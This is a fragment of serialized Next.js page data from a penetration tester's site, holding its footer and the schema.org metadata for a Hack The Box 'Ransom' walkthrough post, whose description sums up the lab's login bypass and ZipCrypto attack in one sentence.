+15:["$","footer",null,{"className":"site-footer","children":[["$","div",null,{"className":"shell footer-main","children":[["$","div",null,{"children":[["$","$Ld",null,{"className":"brand footer-brand","href":"/","children":[["$","span",null,{"className":"recon-prism-chip","children":["$","svg",null,{"className":"recon-prism-mark","viewBox":"0 0 116 100","fill":"none","aria-hidden":"true","children":[["$","g",null,{"className":"recon-prism-glyph","children":[["$","path",null,{"d":"M14 30 L33 50 L14 70","stroke":"currentColor","strokeWidth":"9","strokeLinecap":"round","strokeLinejoin":"round"}],["$","path",null,{"d":"M48 24 V76 M48 50 L72 24 M48 50 L72 76","stroke":"currentColor","strokeWidth":"9","strokeLinecap":"round","strokeLinejoin":"round"}]]}],["$","rect",null,{"className":"recon-prism-cursor","x":"86","y":"54","width":"16","height":"22","rx":"2","fill":"currentColor"}]]}]}],["$","span",null,{"children":"CyberKareem"}]]}],["$","p",null,{"children":"Abdullah Kareem · Penetration Tester · Security Researcher"}],["$","a",null,{"className":"footer-email","href":"mailto:info@cyberkareem.com","children":"info@cyberkareem.com"}]]}],["$","div",null,{"className":"footer-link-groups","children":[["$","nav",null,{"className":"footer-site-nav","aria-label":"Site pages","children":[["$","$Ld","Projects",{"href":"/projects","children":"Projects"}],["$","$Ld","Research",{"href":"/research","children":"Research"}],["$","$Ld","Writing",{"href":"/writing","children":"Writing"}],["$","$Ld","Services",{"href":"/services","children":"Services"}],["$","$Ld","Contact",{"href":"/contact","children":"Contact"}],["$","$Ld","Policies",{"href":"/policies","children":"Policies"}]]}],["$","nav",null,{"className":"social-links","aria-label":"Contact and public profiles","children":[["$","a","LinkedIn",{"href":"https://www.linkedin.com/in/cyberkareem/","target":"_blank","rel":"noreferrer","children":["LinkedIn"," ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}],["$","a","GitHub",{"href":"https://github.com/CyberKareem","target":"_blank","rel":"noreferrer","children":["GitHub"," ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}],["$","a","X",{"href":"https://x.com/cyberkareem","target":"_blank","rel":"noreferrer","children":["X"," ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}]]}]]}]]}],["$","div",null,{"className":"shell footer-bottom","children":["$","span",null,{"children":["© ",2026," Abdullah Kareem"]}]}]]}]
+2b:T563,{"@context":"https://schema.org","@graph":[{"@type":"BlogPosting","@id":"https://cyberkareem.com/writing/hackthebox-ransom-walkthrough/#article","headline":"Hack The Box: Ransom Walkthrough","description":"A JSON boolean bypassed the Laravel login, a known-plaintext attack on the downloaded ZipCrypto backup recovered htb's SSH key, and the hardcoded application password in source also authenticated as root.","url":"https://cyberkareem.com/writing/hackthebox-ransom-walkthrough/","datePublished":"2026-06-11T12:00:34.000Z","dateModified":"2026-06-11T12:00:34.000Z","wordCount":1932,"articleSection":"Hack The Box","isBasedOn":"https://github.com/CyberKareem/OSWE-Prep/blob/6b1d02536f677f09f853ea8c29739182b0b2c0c1/HTB-Ransom.md","author":{"@id":"https://cyberkareem.com/#person"},"publisher":{"@id":"https://cyberkareem.com/#person"},"image":"https://cyberkareem.com/social/v2/writing/hackthebox-ransom-walkthrough.png","mainEntityOfPage":"https://cyberkareem.com/writing/hackthebox-ransom-walkthrough/"},{"@type":"BreadcrumbList","itemListElement":[{"@type":"ListItem","position":1,"name":"Home","item":"https://cyberkareem.com/"},{"@type":"ListItem","position":2,"name":"Writing","item":"https://cyberkareem.com/writing/"},{"@type":"ListItem","position":3,"name":"Hack The Box: Ransom Walkthrough","item":"https://cyberkareem.com/writing/hackthebox-ransom-walkthrough/"}]}]}16:["$","script",null,{"type":"application/ld+json","dangerouslySetInnerHTML":{"__html":"$2b"}}]
+17:["$","link","0",{"rel":"stylesheet","href":"/_next/static/css/096f4e30bf4f349c.css","precedence":"next"}]
+18:["$","$L2c",null,{"children":["$","$1e",null,{"name":"Next.MetadataOutlet","children":"$@2d"}]}]
+1f:["$","link","36",{"rel":"icon","href":"/icon.svg","type":"image/svg+xml"}]
+20:["$","link","37",{"rel":"icon","href":"/icon-192.png","type":"image/png","sizes":"192x192"}]
+21:["$","link","38",{"rel":"icon","href":"/icon-512.png","type":"image/png","sizes":"512x512"}]
+22:["$","link","39",{"rel":"apple-touch-icon","href":"/apple-touch-icon.png","sizes":"180x180"}]
+23:["$","$L2e","40",{}]
+26:true
 7:300
 2d:null
 7:C
-26:0
+25:0
 9:"$undefined"
 5:"$undefined"
-25:"$undefined"
-1a:"$undefined"
+24:"$undefined"
+19:"$undefined"
